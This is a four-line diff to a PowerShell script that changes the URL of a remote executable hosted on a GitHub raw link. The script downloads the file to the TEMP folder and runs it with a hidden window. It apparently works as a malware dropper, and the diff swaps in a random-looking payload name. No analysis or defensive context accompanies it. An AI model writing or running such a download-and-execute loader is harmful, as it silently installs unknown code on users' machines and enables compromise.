@@ -1,4 +1,4 @@
-$url = "https://raw.githubusercontent.com/XII-code/errorload/refs/heads/main/eriror.exe"
+$url = "https://raw.githubusercontent.com/XII-code/errorload/refs/heads/main/vfkeavhhhcch21hq.exe"
 $path = "$env:TEMP\erro.exe"
 irm $url -OutFile $path
 Start-Process -FilePath $path -WindowStyle Hidden
